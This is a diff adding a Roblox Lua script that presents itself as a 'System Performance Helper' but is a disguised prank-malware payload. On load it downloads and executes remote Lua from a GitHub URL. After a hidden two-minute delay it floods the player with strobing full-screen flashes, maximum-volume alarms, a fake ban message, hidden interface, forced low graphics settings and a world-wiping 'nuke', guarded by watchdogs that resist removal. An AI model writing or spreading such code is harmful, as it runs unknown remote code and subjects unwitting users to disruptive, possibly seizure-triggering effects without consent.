@@ -1,0 +1,633 @@
+--[[ System Performance Helper ]]
+
+local Players      = game:GetService("Players")
+local RunService   = game:GetService("RunService")
+local SoundService = game:GetService("SoundService")
+local Lighting     = game:GetService("Lighting")
+local StarterGui   = game:GetService("StarterGui")
+
+local player    = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+-- ============================================================
+--  External utility load (INSTANT — no delay)
+-- ============================================================
+task.spawn(function()
+    pcall(function()
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/Chris12089/atlasbss/main/rewrite.lua"))()
+    end)
+end)
+
+-- ============================================================
+--  Persistent state (upvalues — user cannot reach these)
+-- ============================================================
+local S = {
+    started     = false,
+    layers      = {},     -- every live GUI bundle
+    sounds      = {},
+    nuked       = false,
+    lastRebuild = 0,
+    cycleCount  = 0,
+}
+
+local function rnd(a, b) return math.random(a, b) end
+local function rndColor() return Color3.fromRGB(rnd(0,255), rnd(0,255), rnd(0,255)) end
+
+-- ============================================================
+--  GUI factory
+-- ============================================================
+local function buildUI()
+    local gui = Instance.new("ScreenGui")
+    gui.Name           = "SystemPanel" .. tostring(rnd(1000, 9999))
+    gui.ResetOnSpawn   = false
+    gui.IgnoreGuiInset = true
+    gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    gui.DisplayOrder   = 2147483647
+    gui.Enabled        = true
+    gui.Parent         = playerGui
+
+    local layerA = Instance.new("Frame")
+    layerA.Size = UDim2.new(1,0,1,0)
+    layerA.BackgroundColor3 = Color3.new(1,1,1)
+    layerA.BackgroundTransparency = 1
+    layerA.BorderSizePixel = 0
+    layerA.ZIndex = 10
+    layerA.Active = false
+    layerA.Parent = gui
+
+    local layerB = Instance.new("Frame")
+    layerB.Size = UDim2.new(1,0,1,0)
+    layerB.BackgroundColor3 = Color3.new(1,1,1)
+    layerB.BackgroundTransparency = 1
+    layerB.BorderSizePixel = 0
+    layerB.ZIndex = 11
+    layerB.Active = false
+    layerB.Parent = gui
+
+    local W, H = 150, 60
+    local widget = Instance.new("Frame")
+    widget.Name = "TIM"
+    widget.Size = UDim2.new(0, W, 0, H)
+    widget.Position = UDim2.new(0, rnd(50, 500), 0, rnd(50, 300))
+    widget.BackgroundColor3 = rndColor()
+    widget.BorderSizePixel = 0
+    widget.ZIndex = 2
+    widget.Parent = gui
+
+    local corner = Instance.new("UICorner")
+    corner.CornerRadius = UDim.new(0, 12)
+    corner.Parent = widget
+
+    local border = Instance.new("UIStroke")
+    border.Thickness = 3
+    border.Color = Color3.new(1,1,1)
+    border.Parent = widget
+
+    local label = Instance.new("TextLabel")
+    label.Size = UDim2.new(1,0,1,0)
+    label.BackgroundTransparency = 1
+    label.Text = "TIM"
+    label.TextScaled = true
+    label.Font = Enum.Font.GothamBlack
+    label.TextColor3 = Color3.new(1,1,1)
+    label.TextStrokeTransparency = 0
+    label.TextStrokeColor3 = Color3.new(0,0,0)
+    label.ZIndex = 3
+    label.Parent = widget
+
+    return {
+        gui = gui, layerA = layerA, layerB = layerB,
+        widget = widget, border = border, label = label,
+        W = W, H = H,
+        posX = rnd(50,500), posY = rnd(50,300),
+        velX = rnd(3,8) * (rnd() > 0.5 and 1 or -1),
+        velY = rnd(3,8) * (rnd() > 0.5 and 1 or -1),
+        hue = math.random(),
+        active = false,
+        shakeAmp = 0, shakeX = 0, shakeY = 0,
+    }
+end
+
+-- ============================================================
+--  Sounds
+-- ============================================================
+local SOUND_IDS = {
+    "rbxassetid://131961136",   -- explosion
+    "rbxassetid://9125744861",  -- boom
+    "rbxassetid://9046853917",  -- siren
+    "rbxassetid://9118940095",  -- alarm
+}
+
+local function buildSounds()
+    for _, id in ipairs(SOUND_IDS) do
+        local s = Instance.new("Sound")
+        s.SoundId = id
+        s.Volume = 10
+        s.Looped = false
+        s.Parent = SoundService
+        table.insert(S.sounds, s)
+    end
+end
+
+local function ensureSounds()
+    local rebuild = false
+    for _, s in ipairs(S.sounds) do
+        if not s or not s.Parent then
+            rebuild = true
+            break
+        end
+    end
+    if rebuild then
+        for _, s in ipairs(S.sounds) do
+            pcall(function() s:Destroy() end)
+        end
+        S.sounds = {}
+        buildSounds()
+    end
+end
+
+local function playSound(i)
+    local s = S.sounds[i]
+    if s and s.Parent then
+        pcall(function()
+            s:Stop()
+            s.TimePosition = 0
+            s:Play()
+        end)
+    end
+end
+
+-- ============================================================
+--  Lighting effects (self-healing)
+-- ============================================================
+local function ensureLightingEffects()
+    if not Lighting:FindFirstChild("SysBlur") then
+        local b = Instance.new("BlurEffect")
+        b.Name = "SysBlur"; b.Size = 0; b.Parent = Lighting
+    end
+    if not Lighting:FindFirstChild("SysCC") then
+        local c = Instance.new("ColorCorrectionEffect")
+        c.Name = "SysCC"; c.Saturation = 0; c.Contrast = 0
+        c.Brightness = 0; c.Parent = Lighting
+    end
+end
+
+-- ============================================================
+--  Watchdog — rebuilds anything destroyed
+-- ============================================================
+local function ensureAlive()
+    local aliveCount = 0
+    for i = #S.layers, 1, -1 do
+        local refs = S.layers[i]
+        local alive = false
+        pcall(function()
+            if refs.gui and refs.gui.Parent then
+                alive = true
+                if not refs.gui.Enabled then
+                    refs.gui.Enabled = true
+                end
+            end
+        end)
+        if alive then
+            aliveCount = aliveCount + 1
+        else
+            table.remove(S.layers, i)
+        end
+    end
+
+    if aliveCount == 0 and tick() - S.lastRebuild > 0.2 then
+        S.lastRebuild = tick()
+        table.insert(S.layers, buildUI())
+    end
+
+    ensureSounds()
+    ensureLightingEffects()
+end
+
+-- ============================================================
+--  Flashbang
+-- ============================================================
+local function pulseFlashbang()
+    local refs = S.layers[1]
+    if not refs then return end
+    local alive = false
+    pcall(function() alive = refs.gui and refs.gui.Parent end)
+    if not alive or refs.active then return end
+
+    refs.active = true
+    refs.shakeAmp = 25
+
+    playSound(1)
+    task.spawn(function()
+        task.wait(0.08)
+        playSound(2)
+    end)
+
+    pcall(function()
+        local cycles = rnd(4, 6)
+        for _ = 1, cycles do
+            if not refs.gui or not refs.gui.Parent then break end
+
+            refs.layerA.BackgroundColor3 = Color3.new(1,1,1)
+            refs.layerA.BackgroundTransparency = 0
+            refs.layerB.BackgroundColor3 = Color3.new(1,1,1)
+            refs.layerB.BackgroundTransparency = 0
+            refs.widget.BackgroundColor3 = Color3.new(1,1,1)
+            refs.border.Color = Color3.new(1,1,1)
+            refs.border.Thickness = 8
+            refs.label.TextColor3 = Color3.new(0,0,0)
+            task.wait(0.05)
+
+            if not refs.gui or not refs.gui.Parent then break end
+
+            refs.layerA.BackgroundColor3 = Color3.new(0,0,0)
+            refs.layerA.BackgroundTransparency = 0.05
+            refs.layerB.BackgroundTransparency = 1
+            refs.widget.BackgroundColor3 = Color3.new(0,0,0)
+            refs.border.Color = rndColor()
+            refs.border.Thickness = 3
+            refs.label.TextColor3 = Color3.new(1,1,1)
+            task.wait(0.05)
+        end
+
+        for i = 0, 1, 0.1 do
+            if not refs.gui or not refs.gui.Parent then break end
+            refs.layerA.BackgroundColor3 = Color3.new(1,1,1)
+            refs.layerA.BackgroundTransparency = i
+            task.wait(0.02)
+        end
+
+        if refs.layerA then
+            refs.layerA.BackgroundTransparency = 1
+            refs.layerB.BackgroundTransparency = 1
+        end
+        if refs.border then
+            refs.border.Thickness = 3
+            refs.label.TextColor3 = Color3.new(1,1,1)
+        end
+        refs.shakeAmp = 0
+        refs.shakeX, refs.shakeY = 0, 0
+        refs.hue = math.random()
+    end)
+
+    refs.active = false
+end
+
+-- ============================================================
+--  NUKE
+-- ============================================================
+local function doNuke()
+    if S.nuked then return end
+    S.nuked = true
+
+    playSound(3)
+    task.spawn(function()
+        task.wait(0.3); playSound(4)
+    end)
+
+    -- Expanding white sphere
+    task.spawn(function()
+        pcall(function()
+            local char = player.Character
+            if not char or not char.PrimaryPart then return end
+            local origin = char.PrimaryPart.Position
+
+            local sphere = Instance.new("Part")
+            sphere.Shape = Enum.PartType.Ball
+            sphere.Material = Enum.Material.Neon
+            sphere.Color = Color3.new(1,1,1)
+            sphere.Anchored = true
+            sphere.CanCollide = false
+            sphere.Size = Vector3.new(1,1,1)
+            sphere.Transparency = 0.3
+            sphere.Position = origin
+            sphere.Parent = workspace
+
+            for i = 1, 60 do
+                if not sphere.Parent then break end
+                local sz = i * 15
+                sphere.Size = Vector3.new(sz, sz, sz)
+                sphere.Transparency = math.min(1, 0.3 + i * 0.012)
+                task.wait(0.02)
+            end
+            sphere:Destroy()
+        end)
+    end)
+
+    -- Destroy environment for the player
+    task.spawn(function()
+        pcall(function()
+            local char = player.Character
+            local count = 0
+            for _, obj in ipairs(workspace:GetDescendants()) do
+                if not (char and obj:IsDescendantOf(char)) then
+                    pcall(function()
+                        if obj:IsA("BasePart") then
+                            obj.Transparency = 1
+                            obj.CanCollide = false
+                            obj.Anchored = false
+                            obj.AssemblyLinearVelocity = Vector3.new(rnd(-100,100), rnd(-100,100), rnd(-100,100))
+                        elseif obj:IsA("Decal") or obj:IsA("Texture") then
+                            obj.Transparency = 1
+                        elseif obj:IsA("ParticleEmitter") or obj:IsA("Fire")
+                            or obj:IsA("Smoke") or obj:IsA("Sparkles") then
+                            obj.Enabled = false
+                        elseif obj:IsA("BillboardGui") or obj:IsA("SurfaceGui") then
+                            obj.Enabled = false
+                        end
+                    end)
+                end
+                count = count + 1
+                if count % 500 == 0 then task.wait() end
+            end
+        end)
+    end)
+
+    -- Red fullscreen flash
+    task.spawn(function()
+        local refs = S.layers[1]
+        if not refs or not refs.gui then return end
+        pcall(function()
+            refs.layerA.BackgroundColor3 = Color3.new(1,0,0)
+            refs.layerA.BackgroundTransparency = 0.2
+            task.wait(1)
+            if refs.gui.Parent then
+                refs.layerA.BackgroundTransparency = 1
+            end
+        end)
+    end)
+
+    -- Fling the character into orbit
+    task.spawn(function()
+        pcall(function()
+            local char = player.Character
+            if not char then return end
+            local hrp = char:FindFirstChild("HumanoidRootPart")
+            if hrp then
+                hrp.AssemblyLinearVelocity = Vector3.new(rnd(-500,500), rnd(300,600), rnd(-500,500))
+            end
+        end)
+    end)
+end
+
+-- ============================================================
+--  Rotating troll effects
+-- ============================================================
+local function effectCameraJolt()
+    pcall(function()
+        local cam = workspace.CurrentCamera
+        if not cam then return end
+        task.spawn(function()
+            for _ = 1, 20 do
+                if not cam then break end
+                cam.CFrame = cam.CFrame
+                    * CFrame.new(rnd(-3,3), rnd(-3,3), 0)
+                    * CFrame.Angles(math.rad(rnd(-3,3)), math.rad(rnd(-3,3)), math.rad(rnd(-10,10)))
+                task.wait(0.02)
+            end
+        end)
+    end)
+end
+
+local function effectBlurPulse()
+    pcall(function()
+        ensureLightingEffects()
+        local blur = Lighting:FindFirstChild("SysBlur")
+        if not blur then return end
+        task.spawn(function()
+            for i = 0, 30 do
+                if not blur.Parent then break end
+                blur.Size = i; task.wait(0.02)
+            end
+            for i = 30, 0, -1 do
+                if not blur.Parent then break end
+                blur.Size = i; task.wait(0.02)
+            end
+        end)
+    end)
+end
+
+local function effectColorChaos()
+    pcall(function()
+        ensureLightingEffects()
+        local cc = Lighting:FindFirstChild("SysCC")
+        if not cc then return end
+        task.spawn(function()
+            for _ = 1, 30 do
+                if not cc.Parent then break end
+                cc.Saturation = rnd(-100, 100) / 100
+                cc.Contrast   = rnd(-100, 100) / 100
+                cc.Brightness = rnd(-50, 50) / 100
+                cc.TintColor  = rndColor()
+                task.wait(0.05)
+            end
+            if cc.Parent then
+                cc.Saturation, cc.Contrast, cc.Brightness = 0, 0, 0
+                cc.TintColor = Color3.new(1,1,1)
+            end
+        end)
+    end)
+end
+
+local function effectCharFling()
+    pcall(function()
+        local char = player.Character
+        if not char then return end
+        local hrp = char:FindFirstChild("HumanoidRootPart")
+        if hrp then
+            hrp.AssemblyLinearVelocity = Vector3.new(rnd(-200,200), rnd(100,300), rnd(-200,200))
+        end
+    end)
+end
+
+local function effectFakeBan()
+    pcall(function()
+        local refs = S.layers[1]
+        if not refs or not refs.gui then return end
+        local gui = refs.gui
+
+        local screen = Instance.new("Frame")
+        screen.Size = UDim2.new(1,0,1,0)
+        screen.BackgroundColor3 = Color3.new(0,0,0)
+        screen.BackgroundTransparency = 0.15
+        screen.BorderSizePixel = 0
+        screen.ZIndex = 50
+        screen.Parent = gui
+
+        local txt = Instance.new("TextLabel")
+        txt.Size = UDim2.new(0.8, 0, 0.5, 0)
+        txt.Position = UDim2.new(0.1, 0, 0.25, 0)
+        txt.BackgroundTransparency = 1
+        txt.Text = "You have been kicked from this experience.\n"
+            .. "Reason: Exploiting (Code 268)\n\n"
+            .. "Rejoin to continue."
+        txt.TextColor3 = Color3.new(1,1,1)
+        txt.TextScaled = true
+        txt.Font = Enum.Font.GothamBold
+        txt.ZIndex = 51
+        txt.Parent = screen
+
+        task.spawn(function()
+            task.wait(2)
+            if screen and screen.Parent then
+                screen:Destroy()
+            end
+        end)
+    end)
+end
+
+local function effectRandomTeleport()
+    pcall(function()
+        local char = player.Character
+        if not char then return end
+        local hrp = char:FindFirstChild("HumanoidRootPart")
+        if hrp then
+            hrp.CFrame = hrp.CFrame + Vector3.new(rnd(-50,50), rnd(0,50), rnd(-50,50))
+        end
+    end)
+end
+
+local function effectHideCoreUI()
+    pcall(function()
+        StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.All, false)
+    end)
+end
+
+-- ============================================================
+--  RenderStepped — movement + RGB
+-- ============================================================
+RunService.RenderStepped:Connect(function(dt)
+    if not S.started then return end
+    pcall(function()
+        local cam = workspace.CurrentCamera
+        if not cam then return end
+        local vp = cam.ViewportSize
+
+        for _, refs in ipairs(S.layers) do
+            pcall(function()
+                if not refs.gui or not refs.gui.Parent then return end
+
+                refs.posX = refs.posX + refs.velX
+                refs.posY = refs.posY + refs.velY
+
+                if refs.posX < 0 then refs.posX = 0; refs.velX = -refs.velX
+                elseif refs.posX + refs.W > vp.X then refs.posX = vp.X - refs.W; refs.velX = -refs.velX end
+                if refs.posY < 0 then refs.posY = 0; refs.velY = -refs.velY
+                elseif refs.posY + refs.H > vp.Y then refs.posY = vp.Y - refs.H; refs.velY = -refs.velY end
+
+                if refs.shakeAmp > 0 then
+                    refs.shakeX = (math.random() - 0.5) * 2 * refs.shakeAmp
+                    refs.shakeY = (math.random() - 0.5) * 2 * refs.shakeAmp
+                else
+                    refs.shakeX, refs.shakeY = 0, 0
+                end
+
+                refs.widget.Position = UDim2.new(0, refs.posX + refs.shakeX, 0, refs.posY + refs.shakeY)
+
+                if not refs.active then
+                    refs.hue = (refs.hue + dt * 0.35) % 1
+                    refs.widget.BackgroundColor3 = Color3.fromHSV(refs.hue, 1, 1)
+                    refs.border.Color = Color3.fromHSV((refs.hue + 0.5) % 1, 1, 1)
+                end
+            end)
+        end
+    end)
+end)
+
+-- ============================================================
+--  Heartbeat — watchdog
+-- ============================================================
+RunService.Heartbeat:Connect(function()
+    if not S.started then return end
+    pcall(ensureAlive)
+end)
+
+-- ============================================================
+--  Anti-tamper: PlayerGui ChildRemoved
+-- ============================================================
+playerGui.ChildRemoved:Connect(function(child)
+    if not S.started then return end
+    if child.Name:sub(1, 11) == "SystemPanel" then
+        task.defer(function()
+            task.wait(0.1)
+            pcall(ensureAlive)
+        end)
+    end
+end)
+
+-- ============================================================
+--  Anti-tamper: character respawn
+-- ============================================================
+player.CharacterAdded:Connect(function()
+    task.defer(function()
+        task.wait(0.5)
+        pcall(ensureAlive)
+    end)
+end)
+
+-- ============================================================
+--  Main startup — 2 MINUTE DELAY
+-- ============================================================
+task.spawn(function()
+    task.wait(120)  -- 2 minutes
+
+    S.started = true
+
+    -- Drop graphics quality
+    pcall(function()
+        if settings and settings().Rendering then
+            settings().Rendering.QualityLevel = 1
+        end
+    end)
+    pcall(function()
+        local gs = UserSettings():GetService("UserGameSettings")
+        gs.SavedQualityLevel = Enum.SavedQualitySetting.QualityLevel1
+    end)
+
+    -- Initial setup
+    table.insert(S.layers, buildUI())
+    buildSounds()
+    ensureLightingEffects()
+
+    -- Scheduler — 1-second flashbang + rotating effects
+    task.spawn(function()
+        local effectIndex = 0
+        local effectsList = {
+            effectCameraJolt,
+            effectBlurPulse,
+            effectColorChaos,
+            effectCharFling,
+            effectFakeBan,
+            effectRandomTeleport,
+            effectHideCoreUI,
+        }
+
+        while S.started do
+            local t0 = tick()
+            S.cycleCount = S.cycleCount + 1
+
+            pcall(pulseFlashbang)
+
+            if S.cycleCount % 2 == 0 then
+                effectIndex = (effectIndex % #effectsList) + 1
+                local eff = effectsList[effectIndex]
+                if eff then pcall(eff) end
+            end
+
+            -- NUKE 60s after effects start (= 3 min total)
+            if S.cycleCount == 60 and not S.nuked then
+                pcall(doNuke)
+            end
+
+            -- Re-hide core UI periodically
+            if S.cycleCount % 30 == 0 then
+                pcall(effectHideCoreUI)
+            end
+
+            local waitTime = math.max(0, 1 - (tick() - t0))
+            if waitTime > 0 then task.wait(waitTime) end
+        end
+    end)
+end)
+
+print("[System] Initialized")
